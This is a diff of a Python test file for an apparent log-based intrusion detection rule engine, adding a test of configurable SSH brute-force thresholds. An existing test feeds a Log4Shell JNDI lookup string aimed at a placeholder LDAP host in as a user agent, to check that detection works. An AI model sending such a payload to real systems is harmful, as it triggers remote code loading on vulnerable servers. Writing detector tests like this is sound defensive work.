@@ -133,3 +133,9 @@ def test_attack_patterns_are_also_searched_in_the_user_agent():
     [alert] = rules.run_rules([web(0, "/", agent="${jndi:ldap://203.0.113.9/a}")])
     assert (alert.rule, alert.evidence["attack"]) == ("web_attack_pattern", "Log4Shell")
     assert names([web(0, "/", agent="Mozilla/5.0 (compatible; curl; wget)")]) == []
+
+
+def test_thresholds_come_from_the_settings():
+    strict = rules.Settings(brute_force_failures=3, brute_force_seconds=10)
+    assert [a.rule for a in rules.run_rules([ssh(i) for i in range(3)], strict)] == ["ssh_brute_force"]
+    assert rules.run_rules([ssh(i * 20) for i in range(5)], strict) == []
